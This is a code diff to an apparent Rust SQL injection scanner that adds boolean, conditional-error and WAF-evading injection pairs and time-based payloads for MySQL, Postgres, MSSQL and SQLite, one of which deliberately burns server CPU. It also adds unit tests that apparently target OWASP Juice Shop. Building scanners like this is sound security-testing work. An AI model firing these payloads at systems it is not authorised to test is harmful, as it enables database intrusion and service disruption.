@@ -24,7 +24,13 @@ impl<'a> Scanner<'a> {
             if rounds >= 2 {
                 let t_min = true_sims.iter().cloned().fold(1.0_f64, f64::min);
                 let f_max = false_sims.iter().cloned().fold(0.0_f64, f64::max);
-                if oracle_confirmed(t_min, f_max) {
+                let f_min = false_sims.iter().cloned().fold(1.0_f64, f64::min);
+                let t_max = true_sims.iter().cloned().fold(0.0_f64, f64::max);
+                // Normal orientation (AND pairs): true~baseline, false
+                // diverges. Inverted (OR pairs): false~baseline, true
+                // expands/diverges. Either reproducible separation is
+                // an oracle.
+                if oracle_confirmed(t_min, f_max) || oracle_confirmed(f_min, t_max) {
                     break;
                 }
                 // Rejected: true and false behave the same twice.
@@ -39,10 +45,17 @@ impl<'a> Scanner<'a> {
         }
         let t_min = true_sims.iter().cloned().fold(1.0_f64, f64::min);
         let f_max = false_sims.iter().cloned().fold(0.0_f64, f64::max);
+        let f_min = false_sims.iter().cloned().fold(1.0_f64, f64::min);
+        let t_max = true_sims.iter().cloned().fold(0.0_f64, f64::max);
         if oracle_confirmed(t_min, f_max) {
             let conf = oracle_confidence(t_min, f_max, rounds);
             Ok((Some(format!(
                 "{label}: true~baseline (min sim {t_min:.2}), false diverges (max sim {f_max:.2}), {rounds} A/B rounds, confidence {conf:.2}"
+            )), rounds, true))
+        } else if oracle_confirmed(f_min, t_max) {
+            let conf = oracle_confidence(f_min, t_max, rounds);
+            Ok((Some(format!(
+                "{label}: false~baseline (min sim {f_min:.2}), true diverges (max sim {t_max:.2}), {rounds} A/B rounds, confidence {conf:.2}"
             )), rounds, true))
         } else {
             Ok((None, rounds, false))
@@ -114,7 +127,7 @@ impl<'a> Scanner<'a> {
 
         // 2) Adaptive oracle: probe the inferred context first, stop at
         // the first reproducible confirmation, skip the other contexts.
-        let candidates = oracle_candidates(context, &value, quote_error);
+        let candidates = oracle_candidates(context, &value, quote_error, self.cfg.deep);
         let mut confirmed_label: Option<&str> = None;
         let mut skipped: Vec<&str> = Vec::new();
         for (label, t, f, points) in &candidates {
@@ -192,39 +205,45 @@ impl<'a> Scanner<'a> {
         // full separation, MAD-based z-score).
         if self.cfg.allow_timing {
             let samples = self.cfg.repeats.max(3);
-            let mut slow = Vec::new();
-            let mut fast = Vec::new();
-            for i in 0..samples {
-                let slow_payload = format!("{value}' AND SLEEP(2)-- -");
-                let fast_payload = format!("{value}' AND SLEEP(0)-- -");
-                if i % 2 == 0 {
-                    let (_, fp) = self.fetch_value(param, &slow_payload)?;
-                    slow.push(fp.elapsed_ms);
-                    let (_, fp) = self.fetch_value(param, &fast_payload)?;
-                    fast.push(fp.elapsed_ms);
-                } else {
-                    let (_, fp) = self.fetch_value(param, &fast_payload)?;
-                    fast.push(fp.elapsed_ms);
-                    let (_, fp) = self.fetch_value(param, &slow_payload)?;
-                    slow.push(fp.elapsed_ms);
+            for (label, slow_payload, fast_payload) in timing_families(context, &value) {
+                let mut slow = Vec::new();
+                let mut fast = Vec::new();
+                for i in 0..samples {
+                    if i % 2 == 0 {
+                        let (_, fp) = self.fetch_value(param, &slow_payload)?;
+                        slow.push(fp.elapsed_ms);
+                        let (_, fp) = self.fetch_value(param, &fast_payload)?;
+                        fast.push(fp.elapsed_ms);
+                    } else {
+                        let (_, fp) = self.fetch_value(param, &fast_payload)?;
+                        fast.push(fp.elapsed_ms);
+                        let (_, fp) = self.fetch_value(param, &slow_payload)?;
+                        slow.push(fp.elapsed_ms);
+                    }
                 }
-            }
-            let s = timing_stats(&slow);
-            let f = timing_stats(&fast);
-            let (confirmed, delta, z) = timing_verdict(&slow, &fast);
-            let stats = format!(
-                "slow median {}ms (MAD {}, range {}-{}ms, n={}), control median {}ms (MAD {}, range {}-{}ms, n={}), delta {delta}ms, robust z {z:.1}",
-                s.median, s.mad, s.min, s.max, s.n,
-                f.median, f.mad, f.min, f.max, f.n,
-            );
-            if confirmed {
-                finding.score += 50;
-                finding.evidence.push(format!("timing oracle: {stats}"));
-            } else if delta >= 1000 {
-                finding.score += 15;
-                finding.evidence.push(format!(
-                    "timing signal inconclusive (delta without separation/robust z): {stats}"
-                ));
+                let s = timing_stats(&slow);
+                let f = timing_stats(&fast);
+                let (confirmed, delta, z) = timing_verdict(&slow, &fast);
+                let stats = format!(
+                    "slow median {}ms (MAD {}, range {}-{}ms, n={}), control median {}ms (MAD {}, range {}-{}ms, n={}), delta {delta}ms, robust z {z:.1}",
+                    s.median, s.mad, s.min, s.max, s.n,
+                    f.median, f.mad, f.min, f.max, f.n,
+                );
+                if confirmed {
+                    // A robust timing verdict (median delta, full
+                    // separation, MAD z) is a confirmed oracle on
+                    // its own, same weight as a boolean pair.
+                    finding.score += 70;
+                    finding
+                        .evidence
+                        .push(format!("timing oracle [{label}]: {stats}"));
+                    break;
+                } else if delta >= 1000 {
+                    finding.score += 15;
+                    finding.evidence.push(format!(
+                        "timing signal inconclusive [{label}] (delta without separation/robust z): {stats}"
+                    ));
+                }
             }
         }
 
@@ -235,6 +254,43 @@ impl<'a> Scanner<'a> {
         ));
         Ok(finding)
     }
+}
+
+/// Timing payload families per DBMS, tried in order until one
+/// confirms. SQLite has no sleep: a heavy LIKE/HEX/RANDOMBLOB
+/// expression is the standard substitute, kept last because it
+/// burns server CPU. MSSQL uses a stacked WAITFOR DELAY.
+pub(crate) fn timing_families(
+    context: SqlContext,
+    value: &str,
+) -> Vec<(&'static str, String, String)> {
+    let q = if context == SqlContext::Numeric {
+        ""
+    } else {
+        "'"
+    };
+    vec![
+        (
+            "mysql",
+            format!("{value}{q} AND SLEEP(2)-- -"),
+            format!("{value}{q} AND SLEEP(0)-- -"),
+        ),
+        (
+            "postgres",
+            format!("{value}{q} AND (SELECT pg_sleep(2))-- -"),
+            format!("{value}{q} AND (SELECT pg_sleep(0))-- -"),
+        ),
+        (
+            "mssql",
+            format!("{value}{q}; WAITFOR DELAY '0:0:2'-- -"),
+            format!("{value}{q}; WAITFOR DELAY '0:0:0'-- -"),
+        ),
+        (
+            "sqlite",
+            format!("{value}{q} AND 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(200000000))))-- -"),
+            format!("{value}{q} AND 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(1))))-- -"),
+        ),
+    ]
 }
 
 /// Ordered boolean/order oracle candidates for a context. The inferred
@@ -251,6 +307,7 @@ pub(crate) fn oracle_candidates(
     context: SqlContext,
     value: &str,
     quote_error: bool,
+    deep: bool,
 ) -> Vec<(&'static str, String, String, i32)> {
     let string_pair = (
         "boolean/string",
@@ -296,15 +353,85 @@ pub(crate) fn oracle_candidates(
             70,
         ),
     ];
+    // Deep families (--deep): OR pairs for non-matching baselines,
+    // double-quoted contexts, conditional-error for content-blind
+    // endpoints, comment-space WAF evasion, numeric closings.
+    let deep_string_pairs = [
+        (
+            "boolean/or",
+            format!("{value}' OR '1'='1"),
+            format!("{value}' OR '1'='2"),
+            70,
+        ),
+        (
+            "boolean/double-quote",
+            format!("{value}\" AND \"1\"=\"1"),
+            format!("{value}\" AND \"1\"=\"2"),
+            70,
+        ),
+        (
+            "boolean/double-quote-paren",
+            format!("{value}\") AND 1=1-- "),
+            format!("{value}\") AND 1=2-- "),
+            70,
+        ),
+        (
+            "boolean/conditional-error",
+            format!("{value}' AND (SELECT CASE WHEN 1=1 THEN 1 ELSE 1/0 END)=1-- "),
+            format!("{value}' AND (SELECT CASE WHEN 1=2 THEN 1 ELSE 1/0 END)=1-- "),
+            70,
+        ),
+        (
+            "boolean/waf-comment",
+            format!("{value}'/**/AND/**/'1'='1"),
+            format!("{value}'/**/AND/**/'1'='2"),
+            70,
+        ),
+    ];
+    let deep_numeric_pairs = [
+        (
+            "boolean/numeric-or",
+            format!("{value} OR 1=1"),
+            format!("{value} OR 1=2"),
+            70,
+        ),
+        (
+            "boolean/numeric-paren",
+            format!("{value}) AND 1=1-- "),
+            format!("{value}) AND 1=2-- "),
+            70,
+        ),
+        (
+            "boolean/numeric-comment",
+            format!("{value} AND 1=1-- "),
+            format!("{value} AND 1=2-- "),
+            70,
+        ),
+        (
+            "boolean/numeric-conditional-error",
+            format!("{value} AND (SELECT CASE WHEN 1=1 THEN 1 ELSE 1/0 END)=1-- "),
+            format!("{value} AND (SELECT CASE WHEN 1=2 THEN 1 ELSE 1/0 END)=1-- "),
+            70,
+        ),
+    ];
     match context {
         SqlContext::Str => {
             let mut v = vec![string_pair, numeric_pair];
             if quote_error {
                 v.extend(closing_pairs);
             }
+            if deep {
+                v.extend(deep_string_pairs);
+            }
             v
         }
-        SqlContext::Numeric => vec![numeric_pair, string_pair],
+        SqlContext::Numeric => {
+            let mut v = vec![numeric_pair, string_pair];
+            if deep {
+                v.extend(deep_numeric_pairs);
+            }
+            v
+        }
         SqlContext::Identifier => vec![order_pair, string_pair, numeric_pair],
     }
 }
@@ -315,13 +442,13 @@ mod tests {
 
     #[test]
     fn closing_pairs_only_after_quote_error() {
-        let plain: Vec<_> = oracle_candidates(SqlContext::Str, "apple", false)
+        let plain: Vec<_> = oracle_candidates(SqlContext::Str, "apple", false, false)
             .iter()
             .map(|c| c.0)
             .collect();
         assert_eq!(plain, ["boolean/string", "boolean/numeric"]);
 
-        let closing = oracle_candidates(SqlContext::Str, "apple", true);
+        let closing = oracle_candidates(SqlContext::Str, "apple", true, false);
         let labels: Vec<_> = closing.iter().map(|c| c.0).collect();
         assert_eq!(
             labels,
@@ -337,5 +464,44 @@ mod tests {
         // Juice Shop search shape: LIKE '%q%' inside double parentheses.
         assert_eq!(closing[2].1, "apple%')) AND 1=1-- ");
         assert_eq!(closing[2].2, "apple%')) AND 1=2-- ");
+    }
+
+    #[test]
+    fn deep_pairs_only_with_deep_flag() {
+        let labels: Vec<_> = oracle_candidates(SqlContext::Str, "apple", false, true)
+            .iter()
+            .map(|c| c.0)
+            .collect();
+        assert_eq!(
+            labels,
+            [
+                "boolean/string",
+                "boolean/numeric",
+                "boolean/or",
+                "boolean/double-quote",
+                "boolean/double-quote-paren",
+                "boolean/conditional-error",
+                "boolean/waf-comment",
+            ]
+        );
+        let numeric: Vec<_> = oracle_candidates(SqlContext::Numeric, "1", false, true)
+            .iter()
+            .map(|c| c.0)
+            .collect();
+        assert!(numeric.contains(&"boolean/numeric-paren"));
+        assert!(numeric.contains(&"boolean/numeric-or"));
+    }
+
+    #[test]
+    fn timing_families_cover_dbms_in_order() {
+        let fams = timing_families(SqlContext::Str, "apple");
+        let labels: Vec<_> = fams.iter().map(|f| f.0).collect();
+        assert_eq!(labels, ["mysql", "postgres", "mssql", "sqlite"]);
+        assert!(fams[1].1.contains("pg_sleep(2)"));
+        assert!(fams[2].1.contains("WAITFOR DELAY '0:0:2'"));
+        assert!(fams[3].1.contains("RANDOMBLOB(200000000)"));
+        // Numeric context: no quote break-out.
+        let numeric = timing_families(SqlContext::Numeric, "1");
+        assert_eq!(numeric[0].1, "1 AND SLEEP(2)-- -");
     }
 }
